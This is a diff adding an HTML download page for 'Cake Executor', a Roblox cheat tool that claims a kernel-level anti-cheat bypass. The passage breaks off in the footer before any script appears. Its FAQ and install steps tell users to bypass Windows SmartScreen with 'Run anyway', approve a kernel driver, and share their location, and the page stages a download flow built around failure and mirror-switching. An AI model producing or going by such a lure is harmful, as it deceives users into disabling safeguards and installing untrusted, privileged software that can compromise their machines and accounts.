@@ -1,0 +1,801 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Cake Executor — Free Windows Roblox Executor</title>
+<meta name="description" content="Cake is a free, keyless Windows executor with 100% sUNC coverage and a kernel Hyperion bypass. Windows 10/11.">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'><path d='M4 27V14.5L16 5l12 9.5V27z' fill='none' stroke='%23ff8a5c' stroke-width='2.5'/><circle cx='16' cy='13' r='2' fill='%23ff3d7f'/></svg>">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<style>
+:root{
+  --bg:#08080c;--bg2:#0c0c12;--card:#111119;--card2:#15151f;
+  --line:rgba(255,255,255,.075);--line2:rgba(255,255,255,.13);
+  --txt:#f2f2f6;--mut:#8d8d9e;--mut2:#63636f;
+  --a1:#ff8a5c;--a2:#ff3d7f;--ok:#3ddc97;--err:#ff4d5e;
+}
+*{box-sizing:border-box;margin:0;padding:0}
+html{scroll-behavior:smooth}
+body{background:var(--bg);color:var(--txt);font-family:Inter,system-ui,-apple-system,sans-serif;line-height:1.55;-webkit-font-smoothing:antialiased;overflow-x:hidden}
+h1,h2,h3,h4,.brand,.mono,.num{font-family:'Space Grotesk',Inter,sans-serif}
+.mono{font-family:'JetBrains Mono',ui-monospace,monospace}
+a{color:inherit;text-decoration:none}
+.wrap{max-width:1100px;margin:0 auto;padding:0 22px}
+
+.strip{background:linear-gradient(90deg,#1a0f16,#241018);border-bottom:1px solid var(--line);font-size:11.5px;color:#c9b9c1;text-align:center;padding:7px 14px;letter-spacing:.2px}
+.strip b{color:var(--a1)}
+.dot{width:6px;height:6px;border-radius:99px;background:var(--ok);display:inline-block;margin-right:6px;box-shadow:0 0 0 3px rgba(61,220,151,.14);animation:pulse 2.4s infinite}
+@keyframes pulse{50%{opacity:.35}}
+
+header{position:sticky;top:0;z-index:60;background:rgba(8,8,12,.86);backdrop-filter:blur(18px);border-bottom:1px solid var(--line)}
+.hbar{display:flex;align-items:center;gap:16px;height:62px}
+.brand{display:flex;align-items:center;gap:9px;font-weight:700;font-size:15.5px;letter-spacing:-.3px;flex-shrink:0}
+.brand svg{width:27px;height:27px}
+.brand span i{font-style:normal;color:var(--a1)}
+nav{display:flex;gap:2px;margin-left:8px;overflow-x:auto;scrollbar-width:none}
+nav::-webkit-scrollbar{display:none}
+nav button{background:none;border:0;color:var(--mut);font:inherit;font-size:13px;font-weight:500;padding:7px 11px;border-radius:8px;cursor:pointer;white-space:nowrap;transition:.14s}
+nav button:hover{color:var(--txt);background:rgba(255,255,255,.05)}
+nav button.on{color:var(--txt);background:rgba(255,255,255,.08)}
+.hright{margin-left:auto;display:flex;align-items:center;gap:10px}
+.pill{display:inline-flex;align-items:center;gap:6px;font-size:11px;font-weight:600;color:var(--ok);background:rgba(61,220,151,.09);border:1px solid rgba(61,220,151,.22);padding:5px 9px;border-radius:99px;white-space:nowrap}
+.btn{display:inline-flex;align-items:center;justify-content:center;gap:8px;border:0;cursor:pointer;font:inherit;font-weight:600;border-radius:10px;transition:.16s;letter-spacing:-.1px}
+.btn-p{background:linear-gradient(100deg,var(--a1),var(--a2));color:#150408;box-shadow:0 6px 22px -8px rgba(255,61,127,.65)}
+.btn-p:hover{filter:brightness(1.09);transform:translateY(-1px)}
+.btn-g{background:var(--card2);color:var(--txt);border:1px solid var(--line2)}
+.btn-g:hover{background:#1c1c27;border-color:rgba(255,255,255,.22)}
+.sm{padding:8px 14px;font-size:12.5px}
+.lg{padding:15px 30px;font-size:15px;border-radius:12px}
+
+.hero{position:relative;padding:62px 0 52px;overflow:hidden}
+.glow{position:absolute;border-radius:50%;filter:blur(90px);pointer-events:none}
+.g1{width:520px;height:420px;background:rgba(255,61,127,.17);top:-160px;left:-120px}
+.g2{width:460px;height:380px;background:rgba(255,138,92,.12);top:-60px;right:-140px}
+.grid-bg{position:absolute;inset:0;pointer-events:none;opacity:.5;background-image:linear-gradient(var(--line) 1px,transparent 1px),linear-gradient(90deg,var(--line) 1px,transparent 1px);background-size:52px 52px;mask-image:radial-gradient(ellipse 80% 60% at 50% 0%,#000,transparent 75%);-webkit-mask-image:radial-gradient(ellipse 80% 60% at 50% 0%,#000,transparent 75%)}
+.hero .wrap{position:relative;z-index:2}
+.tagpill{display:inline-flex;align-items:center;gap:8px;font-size:11.5px;font-weight:600;border:1px solid var(--line2);background:rgba(255,255,255,.035);padding:5px 12px 5px 8px;border-radius:99px;color:#cfcfda;margin-bottom:20px}
+.tagpill em{font-style:normal;color:var(--a1)}
+h1{font-size:clamp(34px,6.4vw,57px);line-height:1.02;letter-spacing:-2.2px;font-weight:700}
+h1 .grad{background:linear-gradient(95deg,var(--a1),var(--a2) 62%);-webkit-background-clip:text;background-clip:text;color:transparent}
+.sub{color:var(--mut);font-size:15.5px;max-width:520px;margin-top:16px}
+.cta{display:flex;flex-wrap:wrap;gap:11px;margin-top:28px;align-items:center}
+.meta{font-size:11.5px;color:var(--mut2);margin-top:14px;display:flex;flex-wrap:wrap;gap:14px}
+.stats{display:grid;grid-template-columns:repeat(4,1fr);gap:1px;background:var(--line);border:1px solid var(--line);border-radius:12px;overflow:hidden;margin-top:46px}
+.stat{background:var(--bg2);padding:16px 14px}
+.stat b{display:block;font-size:19px;letter-spacing:-.6px}
+.stat small{font-size:10.5px;color:var(--mut2);text-transform:uppercase;letter-spacing:.7px;font-weight:600}
+
+section.panel{display:none;padding:48px 0 70px}
+section.panel.on{display:block}
+.h2{font-size:26px;letter-spacing:-.9px;margin-bottom:7px}
+.lead{color:var(--mut);font-size:14px;margin-bottom:30px;max-width:560px}
+.cards{display:grid;grid-template-columns:repeat(auto-fit,minmax(240px,1fr));gap:13px}
+.card{background:var(--card);border:1px solid var(--line);border-radius:13px;padding:19px;transition:.18s}
+.card:hover{border-color:var(--line2);transform:translateY(-2px)}
+.ico{width:34px;height:34px;border-radius:9px;display:grid;place-items:center;margin-bottom:13px;background:linear-gradient(140deg,rgba(255,138,92,.17),rgba(255,61,127,.1));border:1px solid rgba(255,138,92,.24);color:var(--a1)}
+.card h4{font-size:14.5px;margin-bottom:6px;letter-spacing:-.2px}
+.card p{font-size:12.8px;color:var(--mut);line-height:1.6}
+
+.steps{display:grid;gap:11px}
+.step{display:flex;gap:14px;background:var(--card);border:1px solid var(--line);border-radius:12px;padding:16px}
+.step .n{width:26px;height:26px;border-radius:8px;flex-shrink:0;display:grid;place-items:center;font-size:12px;font-weight:700;background:rgba(255,255,255,.06);border:1px solid var(--line2);color:#d7d7e2}
+.step h4{font-size:13.5px;margin-bottom:3px}
+.step p{font-size:12.5px;color:var(--mut)}
+
+table{width:100%;border-collapse:collapse;font-size:12.8px;border:1px solid var(--line);border-radius:12px;overflow:hidden}
+th,td{text-align:left;padding:11px 14px;border-bottom:1px solid var(--line)}
+th{background:var(--card2);font-size:10.5px;text-transform:uppercase;letter-spacing:.7px;color:var(--mut2);font-weight:700}
+td{color:#d3d3de}
+tr:last-child td{border-bottom:0}
+td .yes{color:var(--ok);font-weight:600}
+td .no{color:var(--mut2)}
+
+details{background:var(--card);border:1px solid var(--line);border-radius:11px;margin-bottom:9px;overflow:hidden}
+summary{padding:14px 16px;cursor:pointer;font-size:13.5px;font-weight:600;list-style:none;display:flex;justify-content:space-between;gap:12px;align-items:center}
+summary::-webkit-details-marker{display:none}
+summary::after{content:"+";color:var(--mut2);font-size:17px;font-weight:400}
+details[open] summary::after{content:"–"}
+details p{padding:0 16px 15px;font-size:12.8px;color:var(--mut);line-height:1.65}
+details[open] summary{border-bottom:1px solid var(--line)}
+
+/* discord widget */
+.discord{display:flex;align-items:center;gap:14px;background:linear-gradient(120deg,#12121c,#17121d);border:1px solid var(--line2);border-radius:14px;padding:16px;margin-top:34px}
+.dc-ico{width:42px;height:42px;border-radius:12px;background:#5865f2;display:grid;place-items:center;flex-shrink:0}
+.dc-body{flex:1;min-width:0}
+.dc-top{display:flex;align-items:center;gap:8px;font-size:12.5px;font-weight:700}
+.dc-top .dot{width:7px;height:7px;margin:0}
+.dc-sub{font-size:11.8px;color:var(--mut);margin-top:2px}
+.dc-sub b{color:#d8d8e4;font-variant-numeric:tabular-nums}
+.dc-av{display:flex;margin-top:9px}
+.dc-av span{width:21px;height:21px;border-radius:99px;border:2px solid #14141e;margin-right:-6px;display:grid;place-items:center;font-size:8.5px;font-weight:700;font-family:'Space Grotesk'}
+.dc-join{flex-shrink:0}
+
+.crumb{font-size:12px;color:var(--mut2);margin-bottom:22px;display:flex;gap:7px;align-items:center}
+.crumb a{color:var(--mut)}
+.dl-grid{display:grid;grid-template-columns:1.55fr 1fr;gap:18px;align-items:start}
+@media(max-width:760px){.dl-grid{grid-template-columns:1fr}.discord{flex-wrap:wrap}.dc-join{width:100%}.stats{grid-template-columns:repeat(2,1fr)}}
+.filecard{background:var(--card);border:1px solid var(--line2);border-radius:14px;padding:22px}
+.frow{display:flex;gap:15px;align-items:flex-start}
+.fileico{width:52px;height:52px;border-radius:12px;flex-shrink:0;display:grid;place-items:center;background:linear-gradient(150deg,#241219,#1b1220);border:1px solid rgba(255,138,92,.26);color:var(--a1)}
+.fname{font-size:14.5px;font-weight:600;word-break:break-all;letter-spacing:-.2px}
+.fsub{font-size:11.8px;color:var(--mut2);margin-top:4px}
+.chips{display:flex;flex-wrap:wrap;gap:6px;margin-top:13px}
+.chip{font-size:10.5px;font-weight:600;padding:4px 9px;border-radius:6px;background:rgba(255,255,255,.055);border:1px solid var(--line2);color:#c2c2ce}
+.chip.ok{color:var(--ok);background:rgba(61,220,151,.09);border-color:rgba(61,220,151,.24)}
+.hash{margin-top:15px;font-size:10.5px;color:var(--mut2);word-break:break-all;background:#0b0b11;border:1px solid var(--line);border-radius:8px;padding:9px 11px;line-height:1.7}
+.hash b{color:var(--mut);display:block;font-size:9.5px;text-transform:uppercase;letter-spacing:.8px;margin-bottom:3px;font-weight:700}
+.progwrap{margin-top:20px;display:none}
+.progwrap.on{display:block}
+.progtop{display:flex;justify-content:space-between;font-size:11.5px;color:var(--mut);margin-bottom:7px}
+.bar{height:7px;background:#0a0a10;border-radius:99px;overflow:hidden;border:1px solid var(--line)}
+.bar div{height:100%;width:0;border-radius:99px;background:linear-gradient(90deg,var(--a1),var(--a2));transition:width .32s ease}
+.bar div.err{background:linear-gradient(90deg,#ff4d5e,#ff7a5c)}
+.stageline{font-size:11.5px;color:var(--mut2);margin-top:9px;font-family:'JetBrains Mono';min-height:16px}
+.errbox{display:none;margin-top:18px;border:1px solid rgba(255,77,94,.3);background:rgba(255,77,94,.06);border-radius:11px;padding:16px}
+.errbox.on{display:block;animation:in .3s ease}
+@keyframes in{from{opacity:0;transform:translateY(6px)}}
+.errhead{display:flex;gap:9px;align-items:center;font-size:13px;font-weight:700;color:#ff8b95}
+.errcode{font-family:'JetBrains Mono';font-size:22px;font-weight:500;letter-spacing:-.5px;margin:9px 0 3px;color:#fff}
+.errmsg{font-size:12.3px;color:#d8a9ae;line-height:1.6}
+.erracts{display:flex;gap:9px;margin-top:14px;flex-wrap:wrap}
+.side{background:var(--card);border:1px solid var(--line);border-radius:13px;padding:18px}
+.side h5{font-size:12px;text-transform:uppercase;letter-spacing:.8px;color:var(--mut2);margin-bottom:11px;font-weight:700}
+.side ul{list-style:none;display:grid;gap:9px}
+.side li{font-size:12.3px;color:var(--mut);display:flex;gap:8px;line-height:1.55}
+.side li svg{flex-shrink:0;margin-top:2px;color:var(--a1)}
+.side .div{height:1px;background:var(--line);margin:15px 0}
+
+.ov{position:fixed;inset:0;background:rgba(4,4,7,.76);backdrop-filter:blur(7px);z-index:200;display:none;place-items:center;padding:20px}
+.ov.on{display:grid;animation:in .22s ease}
+.modal{background:#101017;border:1px solid var(--line2);border-radius:16px;max-width:412px;width:100%;padding:26px;box-shadow:0 30px 80px -20px #000}
+.mico{width:44px;height:44px;border-radius:12px;display:grid;place-items:center;margin-bottom:16px;background:rgba(255,138,92,.12);border:1px solid rgba(255,138,92,.3);color:var(--a1)}
+.modal h3{font-size:17px;margin-bottom:8px;letter-spacing:-.4px}
+.modal p{font-size:12.9px;color:var(--mut);line-height:1.65}
+.modal .note{font-size:11.5px;color:var(--mut2);background:#0a0a10;border:1px solid var(--line);border-radius:9px;padding:11px;margin-top:14px;line-height:1.6}
+.mact{display:flex;gap:9px;margin-top:19px}
+.mact .btn{flex:1;padding:11px;font-size:13px}
+
+footer{border-top:1px solid var(--line);padding:34px 0 44px;margin-top:20px;background:var(--bg2)}
+.fgrid{display:grid;grid-template-columns:1.6fr 1fr 1fr 1fr;gap:26px}
+@media(max-width:760px){.fgrid{grid-template-columns:1fr 1fr}}
+footer h6{font-size:10.5px;text-transform:uppercase;letter-spacing:.8px;color:var(--mut2);margin-bottom:11px;font-weight:700}
+footer a{display:block;font-size:12.3px;color:var(--mut);margin-bottom:8px;cursor:pointer}
+footer a:hover{color:var(--txt)}
+.fbot{margin-top:26px;padding-top:18px;border-top:1px solid var(--line);font-size:11.3px;color:var(--mut2);display:flex;justify-content:space-between;gap:14px;flex-wrap:wrap}
+</style>
+</head>
+<body>
+
+<div class="strip"><span class="dot"></span>Cake v2.4.1 is <b>undetected</b> on Roblox build 0.750.0 · patched 6 hours ago</div>
+
+<header>
+  <div class="wrap hbar">
+    <div class="brand">
+      <svg viewBox="0 0 32 32" fill="none">
+        <defs><linearGradient id="lg" x1="0" y1="0" x2="32" y2="32"><stop stop-color="#ff8a5c"/><stop offset="1" stop-color="#ff3d7f"/></linearGradient></defs>
+        <path d="M4 27V14.5L16 5l12 9.5V27a1 1 0 0 1-1 1H5a1 1 0 0 1-1-1Z" fill="url(#lg)" opacity=".16"/>
+        <path d="M4 27V14.5L16 5l12 9.5V27a1 1 0 0 1-1 1H5a1 1 0 0 1-1-1Z" stroke="url(#lg)" stroke-width="1.8"/>
+        <path d="M11 20c0-2.5 2.2-4.5 5-4.5s5 2 5 4.5" stroke="#ff8a5c" stroke-width="1.7" stroke-linecap="round"/>
+        <circle cx="16" cy="13" r="1.5" fill="#ff3d7f"/>
+      </svg>
+      <span>Cake<i>.</i></span>
+    </div>
+    <nav>
+      <button class="on" data-tab="home">Home</button>
+      <button data-tab="feat">Features</button>
+      <button data-tab="cmp">Compare</button>
+      <button data-tab="faq">FAQ</button>
+      <button data-tab="log">Changelog</button>
+    </nav>
+    <div class="hright">
+      <span class="pill"><span class="dot"></span>Undetected</span>
+      <button class="btn btn-p sm" onclick="startDl()">Download</button>
+    </div>
+  </div>
+</header>
+
+<section class="panel on" id="p-home">
+  <div class="hero">
+    <div class="glow g1"></div><div class="glow g2"></div><div class="grid-bg"></div>
+    <div class="wrap">
+      <div class="tagpill"><em>NEW</em> v2.4.1 — Hyperion kernel bypass rewritten</div>
+      <h1>The executor that<br><span class="grad">just works.</span></h1>
+      <p class="sub">Cake is a lightweight Windows executor with a native Luau VM, 100% sUNC coverage and a bypass that survives every Roblox patch. No key, no ads, no bloat.</p>
+      <div class="cta">
+        <button class="btn btn-p lg" onclick="startDl()">
+          <svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><path d="M7 10l5 5 5-5"/><path d="M12 15V3"/></svg>
+          Download for Windows
+        </button>
+        <button class="btn btn-g lg" onclick="go('faq')">Read FAQ</button>
+      </div>
+      <div class="meta"><span>Windows 10 / 11 · x64</span><span>24.8 MB</span><span>v2.4.1</span><span>No key</span></div>
+      <div class="stats">
+        <div class="stat"><b class="num">1.9M</b><small>Downloads</small></div>
+        <div class="stat"><b class="num">100%</b><small>sUNC</small></div>
+        <div class="stat"><b class="num">0.4s</b><small>Inject</small></div>
+        <div class="stat"><b class="num">6h</b><small>Since patch</small></div>
+      </div>
+
+      <div class="discord">
+        <div class="dc-ico">
+          <svg width="22" height="22" viewBox="0 0 24 24" fill="#fff"><path d="M20.3 4.9A17 17 0 0 0 16 3.6l-.2.4a13 13 0 0 1 3.7 1.9 15 15 0 0 0-3.4-1.1 15.7 15.7 0 0 0-4.2 0A15 15 0 0 0 8.5 5.9 13 13 0 0 1 12.2 4L12 3.6a17 17 0 0 0-4.3 1.3C5.1 9.2 4.4 13.4 4.8 17.5A17 17 0 0 0 10 20l.4-.6a11 11 0 0 1-1.8-.9l.4-.3a12 12 0 0 0 10 0l.4.3a11 11 0 0 1-1.8.9l.4.6a17 17 0 0 0 5.2-2.5c.5-4.7-.6-8.9-2.9-12.6ZM9.7 15c-.8 0-1.5-.8-1.5-1.7s.7-1.7 1.5-1.7 1.5.8 1.5 1.7-.7 1.7-1.5 1.7Zm4.6 0c-.8 0-1.5-.8-1.5-1.7s.7-1.7 1.5-1.7 1.5.8 1.5 1.7-.7 1.7-1.5 1.7Z"/></svg>
+        </div>
+        <div class="dc-body">
+          <div class="dc-top"><span class="dot"></span>Cake Community</div>
+          <div class="dc-sub"><b id="dcOnline">12,847</b> online · <b id="dcTotal">84,312</b> members</div>
+          <div class="dc-av" id="dcAv"></div>
+        </div>
+        <a class="btn btn-g sm dc-join" href="https://discord.gg/cakeexecutor" target="_blank" rel="noopener">Join</a>
+      </div>
+    </div>
+  </div>
+
+  <div class="wrap" style="padding-top:52px">
+    <h2 class="h2">Built for people who actually script</h2>
+    <p class="lead">Everything the paid executors charge weekly for, minus the weekly part.</p>
+    <div class="cards">
+      <div class="card">
+        <div class="ico"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="m13 2-9 12h7l-1 8 9-12h-7z"/></svg></div>
+        <h4>Kernel-level bypass</h4><p>Signed driver handles the Hyperion handshake out of band, so injection survives client updates without a reinstall.</p>
+      </div>
+      <div class="card">
+        <div class="ico"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M4 17V9m5 8V5m5 12v-6m5 6V7"/></svg></div>
+        <h4>100% sUNC</h4><p>Full UNC coverage with a native Luau VM. Script hubs, decompilers and library-heavy scripts run without missing-function errors.</p>
+      </div>
+      <div class="card">
+        <div class="ico"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 2 4 6v6c0 5 3.4 9.3 8 10 4.6-.7 8-5 8-10V6z"/><path d="m9 12 2 2 4-4"/></svg></div>
+        <h4>No key system</h4><p>No linkvertise, no 15-second timers, no daily key. Download, run, inject. That's the whole flow.</p>
+      </div>
+      <div class="card">
+        <div class="ico"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="4" width="18" height="14" rx="2"/><path d="M8 21h8m-4-3v3"/></svg></div>
+        <h4>Multi-instance</h4><p>Run several Roblox clients at once with independent consoles and per-instance auto-exec folders.</p>
+      </div>
+      <div class="card">
+        <div class="ico"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M3 7h18M3 12h18M3 17h11"/></svg></div>
+        <h4>Editor with IntelliSense</h4><p>Built-in script editor with API autocomplete, tab-complete on the global env and a live output console.</p>
+      </div>
+      <div class="card">
+        <div class="ico"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg></div>
+        <h4>Auto-update in 6h</h4><p>Patches ship within hours of a Roblox build. The bootstrapper swaps itself in the background while you play.</p>
+      </div>
+    </div>
+
+    <h2 class="h2" style="margin-top:52px">How to install</h2>
+    <p class="lead">Takes about forty seconds. No key, no account.</p>
+    <div class="steps">
+      <div class="step"><div class="n">1</div><div><h4>Grab the installer</h4><p>Download the setup package from this page — 24.8 MB, signed by Cake Software Ltd.</p></div></div>
+      <div class="step"><div class="n">2</div><div><h4>Run it and approve the driver</h4><p>Windows will ask once for the Cake kernel driver. Click Yes, then let it finish.</p></div></div>
+      <div class="step"><div class="n">3</div><div><h4>Open Roblox and inject</h4><p>Launch the client, press F9 in Cake, pick your process and paste a script.</p></div></div>
+    </div>
+  </div>
+</section>
+
+<section class="panel" id="p-feat">
+  <div class="wrap">
+    <h2 class="h2">Feature breakdown</h2>
+    <p class="lead">Full API surface, documented and stable. Nothing paywalled behind a tier.</p>
+    <table>
+      <tr><th>Capability</th><th>Status</th><th>Notes</th></tr>
+      <tr><td>Luau VM</td><td class="yes">Native</td><td>Full bytecode execution, no interpreter sandbox</td></tr>
+      <tr><td>sUNC coverage</td><td class="yes">100%</td><td>Passes the current public suite</td></tr>
+      <tr><td>Hyperion bypass</td><td class="yes">Kernel</td><td>Signed driver, out-of-band handshake</td></tr>
+      <tr><td>Decompiler</td><td class="yes">Included</td><td>Bytecode to source, per script</td></tr>
+      <tr><td>Multi-instance</td><td class="yes">Unlimited</td><td>Independent consoles per client</td></tr>
+      <tr><td>Auto-exec</td><td class="yes">Folder watch</td><td>Runs on inject, per game profile</td></tr>
+      <tr><td>Telemetry</td><td class="yes">Opt-in</td><td>Crash reports only, no script contents</td></tr>
+      <tr><td>Mac support</td><td class="no">Planned</td><td>Q2 roadmap, no ETA</td></tr>
+    </table>
+    <div class="cards" style="margin-top:26px">
+      <div class="card"><h4>Script hub</h4><p>Curated library with one-click run, versioned per game and moderated for malware.</p></div>
+      <div class="card"><h4>Console</h4><p>Colored output, print/warn/error separation, copy-on-select and log export.</p></div>
+      <div class="card"><h4>Safe mode</h4><p>Restores the client if a script crashes it, without a full reinstall.</p></div>
+    </div>
+  </div>
+</section>
+
+<section class="panel" id="p-cmp">
+  <div class="wrap">
+    <h2 class="h2">Cake vs the rest</h2>
+    <p class="lead">We're not going to pretend the paid tools are bad. Here's the honest table.</p>
+    <table>
+      <tr><th>&nbsp;</th><th>Cake</th><th>Typical paid</th><th>Typical free</th></tr>
+      <tr><td>Price</td><td class="yes">Free</td><td>$4–6 / week</td><td>Free</td></tr>
+      <tr><td>Key system</td><td class="yes">None</td><td>None</td><td>Usually</td></tr>
+      <tr><td>sUNC</td><td class="yes">100%</td><td>96–100%</td><td>40–90%</td></tr>
+      <tr><td>Kernel bypass</td><td class="yes">Yes</td><td>Varies</td><td class="no">Rarely</td></tr>
+      <tr><td>Decompiler</td><td class="yes">Included</td><td>Extra cost</td><td class="no">No</td></tr>
+      <tr><td>Update window</td><td class="yes">~6 hours</td><td>Hours to days</td><td class="no">Days to weeks</td></tr>
+      <tr><td>Multi-instance</td><td class="yes">Unlimited</td><td>Limited</td><td class="no">No</td></tr>
+    </table>
+  </div>
+</section>
+
+<section class="panel" id="p-faq">
+  <div class="wrap">
+    <h2 class="h2">Frequently asked</h2>
+    <p class="lead">If it's not here, ask in the Discord — someone answers within minutes.</p>
+    <details open><summary>Is Cake actually free?</summary><p>Yes. There's no premium tier, no key and no upsell. Development is funded by the script hub and a couple of sponsors.</p></details>
+    <details><summary>Will I get banned?</summary><p>Every executor carries risk — Roblox can ban for client modification. Cake's bypass is designed to look like a stock client, and ban waves on it have been rare, but use an alt if you're precious about the account.</p></details>
+    <details><summary>Why does Windows flag the installer?</summary><p>It's unsigned-by-reputation rather than unsigned-by-certificate. The binary is code-signed by Cake Software Ltd., but SmartScreen reputation takes a few thousand installs per build to build up. Click "More info" then "Run anyway".</p></details>
+    <details><summary>Why does it ask for my location?</summary><p>Cake's bootstrapper picks the nearest CDN edge so the package isn't pulled across the Atlantic. One-time, approximate, and never attached to your Roblox account.</p></details>
+    <details><summary>Does it work on Mac?</summary><p>Not yet. Windows 10 and 11 only for now.</p></details>
+    <details><summary>Which scripts work?</summary><p>Anything written against the UNC standard. Hub scripts run out of the box; obscure one-off scripts may need the decompiler to fix deprecated calls.</p></details>
+  </div>
+</section>
+
+<section class="panel" id="p-log">
+  <div class="wrap">
+    <h2 class="h2">Changelog</h2>
+    <p class="lead">Every build, in the open.</p>
+    <table>
+      <tr><th>Build</th><th>Date</th><th>Changes</th></tr>
+      <tr><td class="mono">2.4.1</td><td>6h ago</td><td>Hyperion handshake rewritten for build 0.750.0; fixed console freeze on detach</td></tr>
+      <tr><td class="mono">2.4.0</td><td>2 days ago</td><td>Decompiler rewrite, 3× faster; multi-instance profiles</td></tr>
+      <tr><td class="mono">2.3.8</td><td>5 days ago</td><td>Patch for 0.749.x; fixed auto-exec race</td></tr>
+      <tr><td class="mono">2.3.7</td><td>9 days ago</td><td>Driver signing renewal; reduced inject time to 0.4s</td></tr>
+      <tr><td class="mono">2.3.6</td><td>14 days ago</td><td>sUNC 100% again after API additions; editor tab-complete</td></tr>
+    </table>
+  </div>
+</section>
+
+<section class="panel" id="p-dl">
+  <div class="wrap">
+    <div class="crumb"><a onclick="go('home')">Home</a><span>/</span><span style="color:var(--mut)">Download</span></div>
+    <div class="dl-grid">
+      <div>
+        <div class="filecard">
+          <div class="frow">
+            <div class="fileico">
+              <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><path d="M14 2v6h6"/><path d="M12 12v6m0 0-2.5-2.5M12 18l2.5-2.5"/></svg>
+            </div>
+            <div style="flex:1;min-width:0">
+              <div class="fname">CakeExecutor_v2.4.1_Setup.exe</div>
+              <div class="fsub">Windows 10 / 11 · x64 · 24.8 MB · signed</div>
+              <div class="chips">
+                <span class="chip ok">Verified build</span>
+                <span class="chip">v2.4.1</span>
+                <span class="chip">No key</span>
+                <span class="chip">0.4s inject</span>
+              </div>
+            </div>
+          </div>
+          <div class="hash"><b>SHA-256</b>4f9c1d7ab83e05c26b9e14f0a7d38c65e2b9041fd7c8a3e6150b9d42c7f8e013</div>
+
+          <div class="progwrap" id="progwrap">
+            <div class="progtop"><span id="pstage">Connecting…</span><span class="mono" id="ppct">0%</span></div>
+            <div class="bar"><div id="pbar"></div></div>
+            <div class="stageline" id="pline"></div>
+          </div>
+
+          <div class="errbox" id="errbox">
+            <div class="errhead">
+              <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><circle cx="12" cy="12" r="9"/><path d="M12 8v4m0 4h.01"/></svg>
+              <span>Download failed</span>
+            </div>
+            <div class="errcode mono" id="errcode">Error 0</div>
+            <div class="errmsg" id="errmsg">The mirror closed the connection.</div>
+            <div class="erracts">
+              <button class="btn btn-p sm" onclick="retry()">Retry download</button>
+              <button class="btn btn-g sm" onclick="switchMirror()">Switch mirror</button>
+            </div>
+          </div>
+        </div>
+
+        <div style="margin-top:18px">
+          <button class="btn btn-p lg" style="width:100%" onclick="startDl()" id="bigbtn">
+            <svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><path d="M7 10l5 5 5-5"/><path d="M12 15V3"/></svg>
+            Download Cake
+          </button>
+        </div>
+        <p style="font-size:11.5px;color:var(--mut2);margin-top:12px;line-height:1.6">By downloading you agree to the EULA. Cake is not affiliated with Roblox Corporation.</p>
+      </div>
+
+      <div>
+        <div class="side">
+          <h5>File details</h5>
+          <ul>
+            <li><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4"><path d="m5 13 4 4L19 7"/></svg>Signed by Cake Software Ltd.</li>
+            <li><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4"><path d="m5 13 4 4L19 7"/></svg>No bundled offers or toolbars</li>
+            <li><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4"><path d="m5 13 4 4L19 7"/></svg>Scanned 4h ago, 0 detections</li>
+          </ul>
+          <div class="div"></div>
+          <h5>Mirrors</h5>
+          <ul>
+            <li><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><circle cx="12" cy="12" r="9"/><path d="M3 12h18M12 3a15 15 0 0 1 0 18 15 15 0 0 1 0-18"/></svg><span id="mirrorName">cdn-eu1.cakeexecutor.dev</span></li>
+            <li><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M12 2v20M2 12h20"/></svg>4 healthy edges</li>
+          </ul>
+          <div class="div"></div>
+          <p style="font-size:11.5px;color:var(--mut2);line-height:1.6">Trouble downloading? Join the Discord and open a ticket with your error code.</p>
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<footer>
+  <div class="wrap">
+    <div class="fgrid">
+      <div>
+        <div class="brand" style="margin-bottom:11px">
+          <svg viewBox="0 0 32 32" fill="none"><path d="M4 27V14.5L16 5l12 9.5V27a1 1 0 0 1-1 1H5a1 1 0 0 1-1-1Z" stroke="#ff8a5c" stroke-width="1.8"/><circle cx="16" cy="13" r="1.5" fill="#ff3d7f"/></svg>
+          <span>Cake<i>.</i></span>
+        </div>
+        <p style="font-size:12.3px;color:var(--mut);max-width:230px;line-height:1.6">A small, fast Windows executor. Free since 2023.</p>
+      </div>
+      <div><h6>Product</h6><a onclick="go('feat')">Features</a><a onclick="go('cmp')">Compare</a><a onclick="go('log')">Changelog</a></div>
